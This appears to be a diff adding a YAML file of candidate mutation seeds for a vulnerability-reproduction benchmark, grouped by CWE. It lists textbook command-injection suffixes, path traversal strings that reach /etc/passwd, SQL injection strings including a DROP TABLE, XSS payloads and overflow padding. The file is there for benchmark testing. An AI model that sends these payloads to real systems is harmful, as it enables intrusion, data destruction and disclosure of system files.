@@ -1,0 +1,71 @@
+# PatchProofBench-curation mutation profiles.
+# These are candidate mutation seeds only. They do NOT count as accepted mutants until
+# verify-reproducer/QA confirms that each mutant triggers the same labeled event on the
+# vulnerable build and does not trigger it on the fixed build.
+# Keep this as external data so projects can maintain task/CWE profiles without code edits.
+CWE-78:
+  mode: text_suffix_matrix
+  prefixes: ["127.0.0.1", "localhost", "8.8.8.8", "example.com"]
+  suffixes:
+    - "; id"
+    - "&& id"
+    - "| id"
+    - "`id`"
+    - "$(id)"
+    - "; echo PPB_MARKER"
+    - "&& echo PPB_MARKER"
+    - "|| echo PPB_MARKER"
+    - "\n id"
+    - "'; id; echo '"
+  notes: "Draft command-injection mutations; validate against the verified reproducer command and trace."
+CWE-22:
+  mode: literal_payloads
+  payloads:
+    - "../etc/passwd"
+    - "../../etc/passwd"
+    - "../../../etc/passwd"
+    - "..%2f..%2fetc%2fpasswd"
+    - "....//....//etc/passwd"
+    - "/etc/passwd"
+    - "..\\..\\windows\\win.ini"
+    - "%2e%2e/%2e%2e/etc/passwd"
+    - "uploads/../../../../etc/passwd"
+  notes: "Draft path traversal mutations; specialize target file/root and OS path semantics."
+CWE-89:
+  mode: literal_payloads
+  payloads:
+    - "' OR '1'='1"
+    - "admin'--"
+    - "' UNION SELECT NULL--"
+    - "1; DROP TABLE users;--"
+    - "' OR 1=1#"
+    - "') OR ('1'='1"
+    - "'/**/OR/**/1=1--"
+    - "' OR SLEEP(1)--"
+  notes: "Draft SQLi mutations; specialize DB dialect and sink."
+CWE-79:
+  mode: literal_payloads
+  payloads:
+    - "<script>alert(1)</script>"
+    - "<img src=x onerror=alert(1)>"
+    - "<svg onload=alert(1)>"
+    - "javascript:alert(1)"
+    - "\"><script>alert(1)</script>"
+    - "&lt;script&gt;alert(1)&lt;/script&gt;"
+    - "<body onload=alert(1)>"
+    - "<iframe src=javascript:alert(1)>"
+  notes: "Draft XSS mutations; specialize context: HTML body, attribute, URL, script."
+CWE-119:
+  mode: boundary_text_seeds
+  payloads:
+    - "AAAAAAAA"
+    - "AAAAAAAAAAAAAAAA"
+    - "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+    - "SIZE=4294967295\nAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+  notes: "Draft only; memory-safety CVEs usually need format-aware binary mutations."
+CWE-125:
+  inherit: CWE-119
+CWE-787:
+  inherit: CWE-119
+CWE-416:
+  inherit: CWE-119
